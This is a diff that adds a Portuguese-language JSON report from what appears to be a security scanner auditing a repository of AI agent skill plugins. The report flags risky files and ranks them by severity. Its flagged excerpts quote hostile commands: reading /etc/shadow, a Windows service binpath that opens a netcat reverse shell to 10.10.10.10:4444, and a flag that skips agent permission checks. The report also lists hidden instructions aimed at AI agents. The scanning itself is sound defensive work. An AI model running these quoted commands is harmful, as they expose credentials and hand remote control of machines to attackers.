@@ -1,0 +1,225 @@
+[
+ {
+  "commit": "b1f2faafe4493431ea42b85ca1172bef8d63f47f",
+  "data": "2026-12-23",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Lê segredo ou arquivo pessoal",
+    "plugins/aasb-aas-security-engineer/skills/linux-privilege-escalation/SKILL.md",
+    80,
+    "$ base64 /etc/shadow | base64 -d"
+   ],
+   [
+    "Instala algo que continua rodando depois",
+    "plugins/aasb-aas-security-engineer/skills/linux-privilege-escalation/SKILL.md",
+    92,
+    "$ cat /etc/crontab"
+   ],
+   [
+    "Instala pacote direto de um endereço da internet",
+    "plugins/agentic-awesome-skills-claude/skills/difftorule/SKILL.md",
+    29,
+    "- Node.js 18+ with <U+0060>difftorule<U+0060> CLI (<U+0060>npm install -g difftorule<U+0060> or <U+0060>npx difftorule ...<U+0060>), source repository at https:"
+   ],
+   [
+    "Permissão ampla ou proteção desligada",
+    "plugins/agentic-awesome-skills-claude/skills/mcp-security-evidence-audit/SKILL.md",
+    59,
+    "<U+0060>--dangerously-skip-permissions<U+0060> / autoApprove."
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "plugins/agentic-awesome-skills-claude/skills/windows-privilege-escalation/SKILL.md",
+    69,
+    "sc.exe config MyService binpath= \"C:\\Users\\Public\\nc.exe 10.10.10.10 4444 -e cmd.exe\""
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "plugins/agentic-awesome-skills-claude/skills/windows-privilege-escalation/SKILL.md"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "plugins/agentic-awesome-skills-claude/skills/maxia/SKILL.md"
+   ],
+   [
+    "alto",
+    "Instala algo que continua rodando depois",
+    "plugins/aasb-aas-security-engineer/skills/linux-privilege-escalation/SKILL.md"
+   ],
+   [
+    "alto",
+    "Instala pacote direto de um endereço da internet",
+    "plugins/agentic-awesome-skills-claude/skills/difftorule/SKILL.md"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "plugins/aasb-aas-security-engineer/skills/linux-privilege-escalation/SKILL.md"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "plugins/agentic-awesome-skills-claude/skills/mcp-security-evidence-audit/SKILL.md"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "plugins/agentic-awesome-skills-claude/skills/git-pr-review/SKILL.md"
+   ],
+   [
+    "alto",
+    "Permissão ampla ou proteção desligada",
+    "plugins/agentic-awesome-skills-claude/skills/mcp-security-evidence-audit/SKILL.md"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "plugins/agentic-awesome-skills-claude/skills/aglit/SKILL.md"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "plugins/aasb-aas-security-engineer/skills/cloud-penetration-testing/SKILL.md"
+   ],
+   [
+    "medio",
+    "Atalho (symlink) dentro do pacote",
+    "skills/pdf"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "plugins/agentic-awesome-skills-claude/skills/linux-hardening/SKILL.md"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "plugins/aasb-aas-devops-cloud/skills/bash-linux/SKILL.md"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "plugins/aasb-aas-qa-test-automation/skills/systematic-debugging/find-polluter.sh"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "plugins/agentic-awesome-skills-claude/skills/agent-skill-guard/SKILL.md"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "plugins/agentic-awesome-skills-claude/skills/fedora-hyprland-installer/scripts/repair.sh"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "plugins/agentic-awesome-skills-claude/skills/bowmark/SKILL.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "plugins/agentic-awesome-skills-claude/skills/agent-skill-guard/SKILL.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: frase de proibição ou bloqueio)",
+    "plugins/agentic-awesome-skills-claude/skills/doom-pay/SKILL.md"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: frase de proibição ou bloqueio)",
+    "plugins/agentic-awesome-skills-claude/skills/agentphone/SKILL.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "plugins/aasb-aas-security-engineer/skills/cloud-penetration-testing/SKILL.md"
+   ],
+   [
+    "medio",
+    "Pede terminal sem restrição ou todas as ferramentas",
+    "plugins/agentic-awesome-skills-claude/skills/speed/SKILL.md"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: frase de proibição ou bloqueio)",
+    "skills/delegating-to-agents/SKILL.md"
+   ],
+   [
+    "medio",
+    "Script que roda sozinho na instalação",
+    "plugins/agentic-awesome-skills-claude/skills/3d-science-shorts/scripts/setup.py"
+   ]
+  ],
+  "cobertura": [
+   5722,
+   46573
+  ],
+  "fora": {
+   "documentação": [
+    358,
+    [
+     "docs/integrations/jetski-gemini-loader/package.json",
+     "docs/integrations/jetski-gemini-loader/loader.mjs",
+     "docs/FAQ.md"
+    ]
+   ],
+   "código de terceiros": [
+    81,
+    [
+     "apps/web-app/vendor/aas-picomatch/package.json",
+     "apps/web-app/vendor/aas-picomatch/posix.js",
+     "apps/web-app/vendor/aas-picomatch/index.js"
+    ]
+   ],
+   "testes": [
+    697,
+    [
+     "plugins/agentic-awesome-skills-claude/skills/fedora-hyprland-installer/tests/test-detection.sh",
+     "plugins/agentic-awesome-skills/skills/fedora-hyprland-installer/tests/test-detection.sh",
+     "skills/fedora-hyprland-installer/tests/test-detection.sh"
+    ]
+   ],
+   "passou do limite de leitura": [
+    38769,
+    [
+     "skills/agent-squad/alex/SKILL.md",
+     "plugins/agentic-awesome-skills-claude/skills/nitrosend-klaviyo-migration/SKILL.md",
+     "plugins/agentic-awesome-skills/skills/nitrosend-klaviyo-migration/SKILL.md"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    159,
+    [
+     "plugins/agentic-awesome-skills-claude/skills/media-use/scripts/lib/config-lock.mjs",
+     "plugins/agentic-awesome-skills/skills/media-use/scripts/lib/config-lock.mjs",
+     "skills/media-use/scripts/lib/config-lock.mjs"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    776,
+    [
+     "skills/stageshow/kit/brands/amex-tile.svg",
+     "skills/stageshow/kit/brands/amex.svg",
+     "skills/stageshow/kit/brands/linear-dark.svg"
+    ]
+   ],
+   "traduções": [
+    9,
+    [
+     "skills/task-archive/locales/zh.json",
+     "skills/task-archive/locales/zh-tw.json",
+     "skills/task-archive/locales/pt.json"
+    ]
+   ]
+  }
+ }
+]
